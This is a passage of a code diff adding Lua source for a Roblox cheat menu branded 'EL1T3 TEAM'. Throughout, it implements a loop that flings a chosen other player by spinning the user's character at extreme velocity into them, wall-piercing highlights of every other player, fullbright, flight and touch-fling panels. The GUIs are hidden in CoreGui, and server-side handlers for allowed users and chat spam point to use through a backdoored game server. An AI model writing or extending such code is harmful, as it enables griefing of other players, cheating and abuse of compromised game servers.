+
+local function runLocalFlingTargetCycle(ownerPlr, targetPlr)
+	if not targetPlr or targetPlr == ownerPlr then return end
+	local myChar, myHum, myHrp = getCharacter(ownerPlr)
+	local tHrp = targetPlr.Character and targetPlr.Character:FindFirstChild("HumanoidRootPart")
+	if not (myChar and myHum and myHrp and tHrp) then return end
+	local savedCf, savedGrav, bav, bv = myHrp.CFrame, workspace.Gravity
+	pcall(function()
+		myHum.Sit, myHum.PlatformStand, workspace.Gravity = false, true, 0
+		setCharacterCollisions(myChar, false)
+		bav = Instance.new("BodyAngularVelocity")
+		bav.Name, bav.MaxTorque, bav.AngularVelocity, bav.Parent = "EL1T3_FlyFlingSpin", Vector3.new(1e8, 1e8, 1e8), Vector3.new(0, 9999, 0), myHrp
+		bv = Instance.new("BodyVelocity")
+		bv.Name, bv.MaxForce, bv.Velocity, bv.Parent = "EL1T3_FlyFlingLift", Vector3.new(1e8, 1e8, 1e8), Vector3.new(0, 260, 0), myHrp
+		local deadline = os.clock() + 1.5
+		while targetActionState.flingTarget and os.clock() < deadline do
+			local curTChar = targetPlr and targetPlr.Character
+			local curTHrp = curTChar and curTChar:FindFirstChild("HumanoidRootPart")
+			if not curTHrp then break end
+			local ang = os.clock() * 42
+			local fPos = curTHrp.Position + Vector3.new(math.cos(ang) * 1.1, 0.2, math.sin(ang) * 1.1)
+			myHrp.CFrame = CFrame.lookAt(fPos, curTHrp.Position + Vector3.new(0, 180, 0))
+			myHrp.AssemblyLinearVelocity, myHrp.AssemblyAngularVelocity = Vector3.new(0, 380, 0), Vector3.new(0, 9999, 0)
+			if bv then bv.Velocity = Vector3.new(0, 380, 0) end
+			applyStrongFlingImpulse(curTChar, myHrp)
+			RunService.Heartbeat:Wait()
+		end
+	end)
+	pcall(function()
+		if bav then bav:Destroy() end
+		if bv then bv:Destroy() end
+		workspace.Gravity, myHum.PlatformStand = savedGrav, false
+		myHrp.AssemblyLinearVelocity, myHrp.AssemblyAngularVelocity, myHrp.CFrame = Vector3.zero, Vector3.zero, savedCf
+		if not states.noClip and not states.flying then setCharacterCollisions(myChar, true) end
+	end)
+end
+
+local function startFlingTargetLoop(ownerPlr)
+	flingTargetLoopToken += 1
+	local tok = flingTargetLoopToken
+	task.spawn(function()
+		while targetActionState.flingTarget and flingTargetLoopToken == tok do
+			if targetActionState.selectedPlayer then runLocalFlingTargetCycle(ownerPlr, targetActionState.selectedPlayer) end
+			task.wait(0.15)
+		end
+	end)
+end
+
+local function setPlayerHighlightsEnabled(enabled, ownerPlr)
+	pcall(function()
+		if highlightFolder then highlightFolder:Destroy(); highlightFolder = nil end
+		if not enabled then return end
+		local folder = Instance.new("Folder")
+		folder.Name, folder.Parent = "EL1T3_PlayerHighlights", game:GetService("CoreGui")
+		highlightFolder = folder
+		local activePlr = ownerPlr or player or findInvokerPlayer()
+		for _, plr in ipairs(Players:GetPlayers()) do
+			if plr ~= activePlr and plr.Character then
+				local hl = Instance.new("Highlight")
+				hl.Name, hl.Adornee, hl.FillColor, hl.OutlineColor = "EL1T3_HL_" .. plr.Name, plr.Character, Color3.fromRGB(0, 255, 65), Color3.fromRGB(255, 255, 255)
+				hl.FillTransparency, hl.OutlineTransparency, hl.Parent = 0.55, 0, folder
+			end
+		end
+	end)
+end
+
+local function setFullbrightEnabled(enabled)
+	pcall(function()
+		if enabled then
+			savedLighting = savedLighting or {
+				Brightness = Lighting.Brightness, ClockTime = Lighting.ClockTime,
+				GlobalShadows = Lighting.GlobalShadows, FogEnd = Lighting.FogEnd
+			}
+			Lighting.Brightness, Lighting.ClockTime, Lighting.GlobalShadows, Lighting.FogEnd = 2, 14, false, 1e6
+		elseif savedLighting then
+			Lighting.Brightness, Lighting.ClockTime = savedLighting.Brightness, savedLighting.ClockTime
+			Lighting.GlobalShadows, Lighting.FogEnd = savedLighting.GlobalShadows, savedLighting.FogEnd
+		end
+	end)
+end
+
+local function addTileBg(parent, transparency, tilePx, zIdx)
+	pcall(function()
+		local bg = Instance.new("ImageLabel")
+		bg.Size, bg.BackgroundTransparency, bg.Image = UDim2.new(1, 0, 1, 0), 1, normalizeAssetId(DECAL_ID) or DECAL_ID
+		bg.ImageTransparency, bg.ScaleType, bg.TileSize, bg.ZIndex, bg.Parent = transparency, Enum.ScaleType.Tile, UDim2.new(0, tilePx, 0, tilePx), zIdx, parent
+	end)
+end
+
+local function buildGuiForContext(contextRoot, contextPlayer, isInteractiveClient)
+	if not contextRoot then return end
+	if IS_CLIENT and (not player or (contextPlayer and contextPlayer ~= player)) then return end
+	if IS_SERVER and (not contextPlayer or not isAllowedPlayer(contextPlayer)) then return end
+	local localOwner = contextPlayer or player or findInvokerPlayer()
+	if not localOwner or not isAllowedPlayer(localOwner) then return end
+
+	for _, name in ipairs({"EL1T3_GUI", "EL1T3_TOGGLE_GUI", "EL1T3_FLY_GUI", "EL1T3_TOUCH_FLING", "EL1T3_JOIN_1X_BANNER"}) do
+		pcall(function()
+			local old = contextRoot:FindFirstChild(name); if old then old:Destroy() end
+			local pg = contextPlayer and contextPlayer:FindFirstChildOfClass("PlayerGui")
+			if pg and pg:FindFirstChild(name) then pg[name]:Destroy() end
+		end)
+	end
+
+	local mainFrame, toggleHolder
+	local function setGuiOpen(isOpen)
+		if mainFrame and toggleHolder then mainFrame.Visible, toggleHolder.Visible = isOpen, not isOpen end
+	end
+
+	local syncRemote
+	if contextPlayer then
+		pcall(function()
+			local pg = contextPlayer:FindFirstChildOfClass("PlayerGui")
+			if pg then
+				local oldRem = pg:FindFirstChild("EL1T3_GUI_SYNC"); if oldRem then oldRem:Destroy() end
+				syncRemote = Instance.new("RemoteEvent")
+				syncRemote.Name, syncRemote.Parent = "EL1T3_GUI_SYNC", pg
+			end
+		end)
+	end
+
+	local function openFlyGui()
+		if contextRoot:FindFirstChild("EL1T3_FLY_GUI") then return end
+		local flyScreen = Instance.new("ScreenGui")
+		flyScreen.Name, flyScreen.ResetOnSpawn, flyScreen.ZIndexBehavior = "EL1T3_FLY_GUI", false, Enum.ZIndexBehavior.Sibling
+		protectGui(flyScreen); flyScreen.Parent = contextRoot
+
+		local flyFrame = Instance.new("Frame")
+		flyFrame.Name, flyFrame.Size, flyFrame.Position = "FlyFrame", UDim2.new(0, 220, 0, 118), UDim2.new(0.15, 0, 0.35, 0)
+		flyFrame.BackgroundColor3, flyFrame.BackgroundTransparency, flyFrame.Parent = Color3.fromRGB(14, 20, 14), 0.1, flyScreen
+		safeCorner(flyFrame, UDim.new(0, 6)); safeStroke(flyFrame, Color3.fromRGB(0, 255, 65), 2)
+
+		local flyTitle = Instance.new("TextLabel")
+		flyTitle.Size, flyTitle.Position, flyTitle.BackgroundTransparency = UDim2.new(1, -34, 0, 24), UDim2.new(0, 8, 0, 2), 1
+		flyTitle.Text, flyTitle.TextColor3, flyTitle.Font, flyTitle.TextSize = "1x1x1x1 FLY GUI", Color3.fromRGB(0, 255, 65), Enum.Font.Code, 15
+		flyTitle.TextXAlignment, flyTitle.Parent = Enum.TextXAlignment.Left, flyFrame
+
+		local closeFly = Instance.new("TextButton")
+		closeFly.Size, closeFly.Position, closeFly.BackgroundColor3 = UDim2.new(0, 24, 0, 24), UDim2.new(1, -28, 0, 2), Color3.fromRGB(120, 15, 15)
+		closeFly.Text, closeFly.TextColor3, closeFly.Font, closeFly.TextSize, closeFly.Parent = "X", Color3.fromRGB(255, 255, 255), Enum.Font.FredokaOne, 15, flyFrame
+		safeCorner(closeFly, UDim.new(0, 4))
+
+		local function makeFlyBtn(name, text, pos, size, bg)
+			local b = Instance.new("TextButton")
+			b.Name, b.Size, b.Position, b.BackgroundColor3 = name, size, pos, bg
+			b.Text, b.TextColor3, b.Font, b.TextSize, b.Parent = text, Color3.fromRGB(235, 255, 235), Enum.Font.FredokaOne, 16, flyFrame
+			safeCorner(b, UDim.new(0, 4))
+			return b
+		end
+
+		local upBtn = makeFlyBtn("UpBtn", "UP", UDim2.new(0, 8, 0, 30), UDim2.new(0, 62, 0, 38), Color3.fromRGB(15, 85, 25))
+		local downBtn = makeFlyBtn("DownBtn", "DOWN", UDim2.new(0, 8, 0, 73), UDim2.new(0, 62, 0, 38), Color3.fromRGB(10, 55, 18))
+		local plusBtn = makeFlyBtn("PlusBtn", "+", UDim2.new(0, 76, 0, 30), UDim2.new(0, 34, 0, 38), Color3.fromRGB(20, 110, 35))
+		local minusBtn = makeFlyBtn("MinusBtn", "-", UDim2.new(0, 76, 0, 73), UDim2.new(0, 34, 0, 38), Color3.fromRGB(70, 20, 20))
+
+		local speedBox = Instance.new("TextLabel")
+		speedBox.Size, speedBox.Position, speedBox.BackgroundColor3 = UDim2.new(0, 96, 0, 38), UDim2.new(0, 116, 0, 30), Color3.fromRGB(8, 12, 8)
+		speedBox.Text, speedBox.TextColor3, speedBox.Font, speedBox.TextSize, speedBox.Parent = "SPD: " .. states.flySpeed, Color3.fromRGB(0, 255, 65), Enum.Font.Code, 16, flyFrame
+		safeCorner(speedBox, UDim.new(0, 4))
+
+		local flyToggleBtn = makeFlyBtn("FlyToggle", states.flying and "FLY: ON" or "FLY: OFF", UDim2.new(0, 116, 0, 73), UDim2.new(0, 96, 0, 38), states.flying and Color3.fromRGB(0, 170, 45) or Color3.fromRGB(15, 65, 20))
+		makeDraggable(flyFrame, flyFrame)
+
+		local holdingUp, holdingDown, bv, bg = false, false, nil, nil
+		local function stopFly()
+			states.flying = false
+			flyToggleBtn.Text, flyToggleBtn.BackgroundColor3 = "FLY: OFF", Color3.fromRGB(15, 65, 20)
+			if bv then bv:Destroy(); bv = nil end
+			if bg then bg:Destroy(); bg = nil end
+			local char, hum = getCharacter(contextPlayer)
+			if hum then hum.PlatformStand = false end
+			if char and not states.noClip then setCharacterCollisions(char, true) end
+		end
+
+		flyToggleBtn.MouseButton1Click:Connect(function()
+			if states.flying then stopFly(); return end
+			local char, hum, hrp = getCharacter(contextPlayer)
+			if not (hum and hrp) then return end
+			states.flying, hum.PlatformStand = true, true
+			flyToggleBtn.Text, flyToggleBtn.BackgroundColor3 = "FLY: ON", Color3.fromRGB(0, 170, 45)
+			if states.noClip then setCharacterCollisions(char, false) end
+			bv = Instance.new("BodyVelocity")
+			bv.Name, bv.MaxForce, bv.Velocity, bv.Parent = "EL1T3_FlyBV", Vector3.new(1e5, 1e5, 1e5), Vector3.zero, hrp
+			bg = Instance.new("BodyGyro")
+			bg.Name, bg.MaxTorque, bg.P, bg.CFrame, bg.Parent = "EL1T3_FlyBG", Vector3.new(1e5, 1e5, 1e5), 1e4, hrp.CFrame, hrp
+		end)
+
+		local function setSpeed(delta) states.flySpeed = math.clamp(states.flySpeed + delta, 10, 250); speedBox.Text = "SPD: " .. states.flySpeed end
+		plusBtn.MouseButton1Click:Connect(function() setSpeed(10) end)
+		minusBtn.MouseButton1Click:Connect(function() setSpeed(-10) end)
+		upBtn.MouseButton1Down:Connect(function() holdingUp = true end)
+		upBtn.MouseButton1Up:Connect(function() holdingUp = false end)
+		upBtn.MouseLeave:Connect(function() holdingUp = false end)
+		downBtn.MouseButton1Down:Connect(function() holdingDown = true end)
+		downBtn.MouseButton1Up:Connect(function() holdingDown = false end)
+		downBtn.MouseLeave:Connect(function() holdingDown = false end)
+
+		local flyConn
+		flyConn = RunService.RenderStepped:Connect(function()
+			if not flyScreen.Parent then
+				if flyConn then flyConn:Disconnect() end
+				stopFly(); return
+			end
+			if states.flying then
+				local _, hum, hrp = getCharacter(contextPlayer)
+				if hum and hrp and bv and bg then
+					local vert = ((holdingUp or (isInteractiveClient and UserInputService:IsKeyDown(Enum.KeyCode.Space))) and 1 or 0)
+						- ((holdingDown or (isInteractiveClient and UserInputService:IsKeyDown(Enum.KeyCode.LeftControl))) and 1 or 0)
+					bv.Velocity = (hum.MoveDirection * states.flySpeed) + Vector3.new(0, vert * states.flySpeed, 0)
+					local cam = workspace.CurrentCamera
+					if cam then bg.CFrame = CFrame.lookAt(hrp.Position, hrp.Position + cam.CFrame.LookVector) end
+				end
+			end
+		end)
+
+		closeFly.MouseButton1Click:Connect(function()
+			stopFly()
+			if flyConn then flyConn:Disconnect() end
+			flyScreen:Destroy()
+		end)
+	end
+
+	local function openTouchFlingGui()
+		if contextRoot:FindFirstChild("EL1T3_TOUCH_FLING") then return end
+		local flingScreen = Instance.new("ScreenGui")
+		flingScreen.Name, flingScreen.ResetOnSpawn, flingScreen.ZIndexBehavior = "EL1T3_TOUCH_FLING", false, Enum.ZIndexBehavior.Sibling
+		protectGui(flingScreen); flingScreen.Parent = contextRoot
+
+		local flingFrame = Instance.new("Frame")
+		flingFrame.Size, flingFrame.Position = UDim2.new(0, 160, 0, 92), UDim2.new(0.05, 0, 0.65, 0)
+		flingFrame.BackgroundColor3, flingFrame.BackgroundTransparency, flingFrame.Parent = Color3.fromRGB(14, 20, 14), 0.1, flingScreen
+		safeCorner(flingFrame, UDim.new(0, 6)); safeStroke(flingFrame, Color3.fromRGB(0, 255, 65), 2)
+
+		local lbl = Instance.new("TextLabel")
+		lbl.Size, lbl.Position, lbl.BackgroundTransparency = UDim2.new(1, 0, 0, 28), UDim2.new(0, 0, 0, 4), 1
+		lbl.Text, lbl.TextColor3, lbl.Font, lbl.TextSize, lbl.Parent = "Touch Fling", Color3.fromRGB(0, 255, 65), Enum.Font.FredokaOne, 18, flingFrame
+
+		local toggleBtn = Instance.new("TextButton")
+		toggleBtn.Size, toggleBtn.Position = UDim2.new(1, -24, 0, 36), UDim2.new(0, 12, 0, 40)
+		toggleBtn.BackgroundColor3 = states.touchFling and Color3.fromRGB(0, 170, 45) or Color3.fromRGB(25, 35, 25)
+		toggleBtn.Text, toggleBtn.TextColor3, toggleBtn.Font, toggleBtn.TextSize, toggleBtn.Parent = states.touchFling and "ON" or "OFF", Color3.fromRGB(255, 255, 255), Enum.Font.Code, 18, flingFrame
+		safeCorner(toggleBtn, UDim.new(0, 4)); makeDraggable(flingFrame, flingFrame)
+
+		toggleBtn.MouseButton1Click:Connect(function()
+			states.touchFling = not states.touchFling
+			toggleBtn.Text = states.touchFling and "ON" or "OFF"
+			toggleBtn.BackgroundColor3 = states.touchFling and Color3.fromRGB(0, 170, 45) or Color3.fromRGB(25, 35, 25)
+		end)
+	end
+
+	local toggleGui = Instance.new("ScreenGui")
+	toggleGui.Name, toggleGui.ResetOnSpawn, toggleGui.ZIndexBehavior = "EL1T3_TOGGLE_GUI", false, Enum.ZIndexBehavior.Sibling
+	protectGui(toggleGui); toggleGui.Parent = contextRoot
+
+	toggleHolder = Instance.new("Frame")
+	toggleHolder.Name, toggleHolder.Size, toggleHolder.Position = "ToggleHolder", UDim2.new(0, 232, 0, 42), UDim2.new(0, 18, 0.5, -21)
+	toggleHolder.BackgroundColor3, toggleHolder.BackgroundTransparency, toggleHolder.ClipsDescendants, toggleHolder.Visible = Color3.fromRGB(8, 18, 10), 0.08, true, false
+	toggleHolder:SetAttribute("WasDragged", false); toggleHolder.Parent = toggleGui
+	safeCorner(toggleHolder, UDim.new(0, 5)); safeStroke(toggleHolder, Color3.fromRGB(0, 255, 65), 2)
+	addTileBg(toggleHolder, 0.75, 44, 1)
+
+	local accentBar = Instance.new("Frame")
+	accentBar.Size, accentBar.Position, accentBar.BackgroundColor3, accentBar.BorderSizePixel, accentBar.ZIndex, accentBar.Parent = UDim2.new(0, 6, 1, 0), UDim2.new(0, 0, 0, 0), Color3.fromRGB(0, 255, 65), 0, 2, toggleHolder
+
+	local openBtn = Instance.new("TextButton")
+	openBtn.Name, openBtn.Size, openBtn.Position, openBtn.BackgroundTransparency = "Open1x1x1x1Btn", UDim2.new(1, -54, 1, 0), UDim2.new(0, 6, 0, 0), 1
+	openBtn.Text, openBtn.TextColor3, openBtn.TextStrokeColor3, openBtn.TextStrokeTransparency = "[ 1x1x1x1 // EL1T3 ]", Color3.fromRGB(0, 255, 65), Color3.fromRGB(0, 0, 0), 0
+	openBtn.Font, openBtn.TextSize, openBtn.ZIndex, openBtn.Parent = Enum.Font.Code, 15, 3, toggleHolder
+
+	local function makeStepBtn(parent, txt, xOff, yOff, w, h, onClick)
+		local b = Instance.new("TextButton")
+		b.Size, b.Position, b.BackgroundColor3 = UDim2.new(0, w, 0, h), UDim2.new(1, xOff, 0, yOff), Color3.fromRGB(14, 52, 20)
+		b.Text, b.TextColor3, b.Font, b.TextSize, b.ZIndex = txt, Color3.fromRGB(0, 255, 65), Enum.Font.Code, 12, 8
+		b.Parent = parent
+		safeCorner(b, UDim.new(0, 3)); safeStroke(b, Color3.fromRGB(0, 200, 50), 1)
+		b.MouseButton1Click:Connect(onClick)
+		return b
+	end
+
+	makeStepBtn(toggleHolder, "◄", -46, 3, 20, 17, function() shiftFrameOffset(toggleHolder, -35, 0) end)
+	makeStepBtn(toggleHolder, "►", -24, 3, 20, 17, function() shiftFrameOffset(toggleHolder, 35, 0) end)
+	makeStepBtn(toggleHolder, "▲", -46, 22, 20, 17, function() shiftFrameOffset(toggleHolder, 0, -35) end)
+	makeStepBtn(toggleHolder, "▼", -24, 22, 20, 17, function() shiftFrameOffset(toggleHolder, 0, 35) end)
+
+	local wasDragged = false
+	makeDraggable(openBtn, toggleHolder, function() wasDragged = false end, function(p)
+		if syncRemote then pcall(function() syncRemote:FireServer("MoveToggle", p.X.Scale, p.X.Offset, p.Y.Scale, p.Y.Offset) end) end
+	end, syncRemote, "MoveToggle", true)
+
+	if isInteractiveClient then
+		openBtn.InputChanged:Connect(function(inp)
+			if inp.UserInputType == Enum.UserInputType.MouseMovement or inp.UserInputType == Enum.UserInputType.Touch then wasDragged = true end
+		end)
+	end
+
+	local screenGui = Instance.new("ScreenGui")
+	screenGui.Name, screenGui.ResetOnSpawn, screenGui.ZIndexBehavior = "EL1T3_GUI", false, Enum.ZIndexBehavior.Sibling
+	protectGui(screenGui); screenGui.Parent = contextRoot
+
+	mainFrame = Instance.new("Frame")
+	mainFrame.Name, mainFrame.Size, mainFrame.Position = "MainFrame", UDim2.new(0, 640, 0, 420), UDim2.new(0.5, -320, 0.5, -175)
+	mainFrame.BackgroundColor3, mainFrame.BackgroundTransparency, mainFrame.ClipsDescendants = Color3.fromRGB(12, 18, 12), 0.22, false
+	mainFrame.Parent = screenGui
+	safeCorner(mainFrame, UDim.new(0, 6)); safeStroke(mainFrame, Color3.fromRGB(0, 255, 65), 2)
+
+	local topDecal = Instance.new("ImageLabel")
+	topDecal.Name, topDecal.Size, topDecal.Position = "AnimatedHeaderDecal", UDim2.new(0, 74, 0, 74), UDim2.new(0.5, 0, 0, -40)
+	topDecal.BackgroundTransparency, topDecal.Image, topDecal.ZIndex = 1, normalizeAssetId(DECAL_ID) or DECAL_ID, 7
+	topDecal.Parent = mainFrame
+	attachHeaderDecalMover(screenGui, mainFrame, topDecal)
+
+	local ownerTag = getInvokerName(contextPlayer)
+	local serverContextNow = isRunningOnServerContext(contextPlayer)
+	local titleLabel = Instance.new("TextLabel")
+	titleLabel.Name, titleLabel.Size, titleLabel.Position = "Title", UDim2.new(1, -148, 0, 36), UDim2.new(0, 15, 0, 2)
+	titleLabel.BackgroundTransparency, titleLabel.Text = 1, (serverContextNow and "EL1T3 TEAM [S: " or "EL1T3 TEAM [C: ") .. ownerTag .. "]"
+	titleLabel.TextColor3, titleLabel.TextStrokeColor3, titleLabel.TextStrokeTransparency = Color3.fromRGB(0, 255, 65), Color3.fromRGB(0, 0, 0), 0
+	titleLabel.Font, titleLabel.TextSize, titleLabel.TextXAlignment, titleLabel.ZIndex = Enum.Font.FredokaOne, 22, Enum.TextXAlignment.Left, 5
+	titleLabel.Parent = mainFrame
+
+	makeStepBtn(mainFrame, "◄", -126, 5, 22, 26, function() shiftFrameOffset(mainFrame, -45, 0) end)
+	makeStepBtn(mainFrame, "►", -101, 5, 22, 26, function() shiftFrameOffset(mainFrame, 45, 0) end)
+	makeStepBtn(mainFrame, "▲", -76, 5, 22, 26, function() shiftFrameOffset(mainFrame, 0, -45) end)
+	makeStepBtn(mainFrame, "▼", -51, 5, 22, 26, function() shiftFrameOffset(mainFrame, 0, 45) end)
+
+	local closeBtn = Instance.new("TextButton")
+	closeBtn.Name, closeBtn.Size, closeBtn.Position = "CloseButton", UDim2.new(0, 24, 0, 26), UDim2.new(1, -26, 0, 5)
+	closeBtn.BackgroundColor3, closeBtn.Text, closeBtn.TextColor3 = Color3.fromRGB(110, 18, 18), "X", Color3.fromRGB(255, 255, 255)
+	closeBtn.Font, closeBtn.TextSize, closeBtn.ZIndex, closeBtn.Parent = Enum.Font.GothamBold, 18, 8, mainFrame
+	safeCorner(closeBtn, UDim.new(0, 4))
+
+	closeBtn.MouseButton1Click:Connect(function()
+		setGuiOpen(false)
+		if syncRemote then pcall(function() syncRemote:FireServer("SetOpen", false) end) end
+	end)
+	openBtn.MouseButton1Click:Connect(function()
+		if wasDragged or toggleHolder:GetAttribute("WasDragged") == true then
+			wasDragged = false; toggleHolder:SetAttribute("WasDragged", false); return
+		end
+		setGuiOpen(true)
+		if syncRemote then pcall(function() syncRemote:FireServer("SetOpen", true) end) end
+	end)
+
+	local spamActive, spamTok = false, 0
+	local lastRemoteSpamToggleClock, lastRemoteSpamApplyClock = 0, 0
+	local setSpamToggleUi, emitSpam, clearSpam, syncLiveSpamLabels, toggleSpamStateServer, applySpamTextServer, clearSpamStateServer
+
+	if IS_SERVER and syncRemote then
+		syncRemote.OnServerEvent:Connect(function(plr, act, a, b, c, d)
+			if not isAllowedPlayer(plr) or (contextPlayer and plr ~= contextPlayer) then return end
+			if act == "SetOpen" and type(a) == "boolean" then setGuiOpen(a)
+			elseif act == "MoveMain" and type(d) == "number" then mainFrame.Position = UDim2.new(a, b, c, d)
+			elseif act == "MoveToggle" and type(d) == "number" then toggleHolder.Position = UDim2.new(a, b, c, d)
+			elseif act == "SetSpamActive" and type(a) == "boolean" then
+				lastRemoteSpamToggleClock = os.clock()
+				if toggleSpamStateServer then toggleSpamStateServer(a) end
+			elseif act == "ApplySpam" then
+				lastRemoteSpamApplyClock = os.clock()
+				if applySpamTextServer then applySpamTextServer() end
+			elseif act == "ClearSpam" then
+				lastRemoteSpamToggleClock = os.clock()
+				if clearSpamStateServer then clearSpamStateServer() end
+			end
+		end)
+	end
+
+	local sidebar = Instance.new("ScrollingFrame")
+	sidebar.Name, sidebar.Size, sidebar.Position = "Sidebar", UDim2.new(0, 150, 1, -46), UDim2.new(0, 8, 0, 38)
+	sidebar.BackgroundColor3, sidebar.ScrollBarThickness, sidebar.ScrollBarImageColor3 = Color3.fromRGB(10, 45, 15), 4, Color3.fromRGB(0, 255, 65)
+	sidebar.ClipsDescendants, sidebar.Parent = true, mainFrame
+	safeCorner(sidebar, UDim.new(0, 5)); safeStroke(sidebar, Color3.fromRGB(0, 180, 45), 2)
+	addTileBg(sidebar, 0.78, 72, 0)
+
+	local contentFrame = Instance.new("Frame")
+	contentFrame.Name, contentFrame.Size, contentFrame.Position = "ContentArea", UDim2.new(1, -172, 1, -46), UDim2.new(0, 164, 0, 38)
+	contentFrame.BackgroundColor3, contentFrame.BackgroundTransparency, contentFrame.ClipsDescendants = Color3.fromRGB(8, 14, 8), 0.35, true
+	contentFrame.Parent = mainFrame
+	safeCorner(contentFrame, UDim.new(0, 5)); safeStroke(contentFrame, Color3.fromRGB(0, 180, 45), 2)
+
+	pcall(function()
+		local wm = Instance.new("ImageLabel")
+		wm.Size, wm.Position, wm.BackgroundTransparency = UDim2.new(0, 220, 0, 220), UDim2.new(0.5, -110, 0.5, -110), 1
+		wm.Image, wm.ImageTransparency, wm.ZIndex, wm.Parent = normalizeAssetId(DECAL_ID) or DECAL_ID, 0.88, 0, contentFrame
+	end)
+
+	local function addSliderRow(parent, labelText, minVal, maxVal, defaultVal, yPos, onChanged)
+		local row = Instance.new("Frame")
+		row.Size, row.Position = UDim2.new(1, -10, 0, 36), UDim2.new(0, 5, 0, yPos)
+		row.BackgroundColor3, row.BackgroundTransparency, row.Parent = Color3.fromRGB(14, 38, 18), 0.25, parent
+		safeCorner(row, UDim.new(0, 5))
+
+		local lbl = Instance.new("TextLabel")
+		lbl.Size, lbl.Position, lbl.BackgroundTransparency = UDim2.new(0.45, -6, 1, 0), UDim2.new(0, 8, 0, 0), 1
+		lbl.Text, lbl.TextColor3, lbl.Font, lbl.TextSize = labelText, Color3.fromRGB(235, 255, 235), Enum.Font.FredokaOne, 18
+		lbl.TextXAlignment, lbl.Parent = Enum.TextXAlignment.Left, row
+
+		local track = Instance.new("TextButton")
+		track.Size, track.Position, track.BackgroundColor3 = UDim2.new(0.52, -8, 0, 22), UDim2.new(0.46, 0, 0.5, -11), Color3.fromRGB(8, 25, 10)
+		track.Text, track.AutoButtonColor, track.Parent = "", false, row
+		safeCorner(track, UDim.new(1, 0))
+
+		local fill = Instance.new("Frame")
+		fill.Size, fill.BackgroundColor3, fill.BorderSizePixel = UDim2.new(math.clamp((defaultVal - minVal) / (maxVal - minVal), 0, 1), 0, 1, 0), Color3.fromRGB(0, 220, 55), 0
+		fill.Parent = track
+		safeCorner(fill, UDim.new(1, 0))
+
+		local valText = Instance.new("TextLabel")
+		valText.Size, valText.Position, valText.BackgroundTransparency = UDim2.new(1, 0, 1, 0), UDim2.new(0, 0, 0, 0), 1
+		valText.Text, valText.TextColor3, valText.TextStrokeColor3, valText.TextStrokeTransparency = tostring(defaultVal), Color3.fromRGB(255, 255, 255), Color3.fromRGB(0, 0, 0), 0
+		valText.Font, valText.TextSize, valText.Parent = Enum.Font.Code, 14, track
+
+		local sliding = false
+		local function applyX(px)
+			local rel = math.clamp((px - track.AbsolutePosition.X) / math.max(1, track.AbsoluteSize.X), 0, 1)
+			local v = math.floor(minVal + (maxVal - minVal) * rel + 0.5)
+			fill.Size, valText.Text = UDim2.new(rel, 0, 1, 0), tostring(v)
+			onChanged(v)
+		end
+		track.InputBegan:Connect(function(inp)
+			if inp.UserInputType == Enum.UserInputType.MouseButton1 or inp.UserInputType == Enum.UserInputType.Touch then sliding = true; applyX(inp.Position.X) end
+		end)
+		if isInteractiveClient then
+			UserInputService.InputEnded:Connect(function(inp)
+				if inp.UserInputType == Enum.UserInputType.MouseButton1 or inp.UserInputType == Enum.UserInputType.Touch then sliding = false end
+			end)
+			UserInputService.InputChanged:Connect(function(inp)
+				if sliding and (inp.UserInputType == Enum.UserInputType.MouseMovement or inp.UserInputType == Enum.UserInputType.Touch) then applyX(inp.Position.X) end
+			end)
+		end
+	end
+
+	local function addToggleRow(parent, labelText, yPos, initialOn, onToggle, syncName)
+		local row = Instance.new("Frame")
+		row.Size, row.Position = UDim2.new(1, -10, 0, 34), UDim2.new(0, 5, 0, yPos)
+		row.BackgroundColor3, row.BackgroundTransparency, row.Parent = Color3.fromRGB(14, 38, 18), 0.25, parent
+		safeCorner(row, UDim.new(0, 5))
+
+		local lbl = Instance.new("TextLabel")
+		lbl.Size, lbl.Position, lbl.BackgroundTransparency = UDim2.new(0.68, -8, 1, 0), UDim2.new(0, 8, 0, 0), 1
+		lbl.Text, lbl.TextColor3, lbl.Font, lbl.TextSize = labelText, Color3.fromRGB(235, 255, 235), Enum.Font.FredokaOne, 18
+		lbl.TextXAlignment, lbl.Parent = Enum.TextXAlignment.Left, row
+
+		local btn = Instance.new("TextButton")
+		btn.Size, btn.Position = UDim2.new(0, 95, 0, 26), UDim2.new(1, -102, 0.5, -13)
+		btn.BackgroundColor3 = initialOn and Color3.fromRGB(0, 170, 45) or Color3.fromRGB(12, 55, 18)
+		btn.Text, btn.TextColor3, btn.Font, btn.TextSize = initialOn and "On" or "Off", Color3.fromRGB(235, 255, 235), Enum.Font.FredokaOne, 16
+		btn.Parent = row
+		safeCorner(btn, UDim.new(1, 0))
+
+		local active = initialOn
+		local function applyVisualState(nextVal)
+			active = (nextVal == true)
+			btn.Text = active and "On" or "Off"
+			btn.BackgroundColor3 = active and Color3.fromRGB(0, 170, 45) or Color3.fromRGB(12, 55, 18)
+		end
+
+		btn.MouseButton1Click:Connect(function()
+			if IS_SERVER and syncRemote and syncName == "SetSpamActive" and (os.clock() - lastRemoteSpamToggleClock) < 0.25 then return end
+			local nextState = not active
+			applyVisualState(nextState); onToggle(nextState)
+		end)
+		return btn, applyVisualState
+	end
+
+	local function addActionRow(parent, labelText, yPos, onClick, syncName)
+		local btn = Instance.new("TextButton")
+		btn.Size, btn.Position = UDim2.new(1, -10, 0, 34), UDim2.new(0, 5, 0, yPos)
+		btn.BackgroundColor3, btn.BackgroundTransparency = Color3.fromRGB(14, 48, 20), 0.2
+		btn.Text, btn.TextColor3, btn.Font, btn.TextSize = labelText, Color3.fromRGB(235, 255, 235), Enum.Font.FredokaOne, 18
+		btn.TextXAlignment, btn.Parent = Enum.TextXAlignment.Left, parent
+		safeCorner(btn, UDim.new(0, 5))
+		local pad = Instance.new("UIPadding")
+		pad.PaddingLeft, pad.Parent = UDim.new(0, 8), btn
+		btn.MouseButton1Click:Connect(function()
+			if IS_SERVER and syncRemote and (syncName == "ApplySpam" or syncName == "ClearSpam") and (os.clock() - lastRemoteSpamApplyClock) < 0.25 then return end
+			onClick()
+		end)
+		return btn
+	end
+
+	local function addSectionHeader(parent, text, yPos)
+		local hdr = Instance.new("TextLabel")
+		hdr.Size, hdr.Position = UDim2.new(1, -10, 0, 24), UDim2.new(0, 5, 0, yPos)
+		hdr.BackgroundColor3, hdr.BackgroundTransparency = Color3.fromRGB(10, 34, 15), 0.25
+		hdr.Text, hdr.TextColor3, hdr.TextStrokeColor3, hdr.TextStrokeTransparency = text, Color3.fromRGB(0, 255, 65), Color3.fromRGB(0, 0, 0), 0
+		hdr.Font, hdr.TextSize, hdr.TextXAlignment, hdr.Parent = Enum.Font.Code, 14, Enum.TextXAlignment.Left, parent
+		safeCorner(hdr, UDim.new(0, 4))
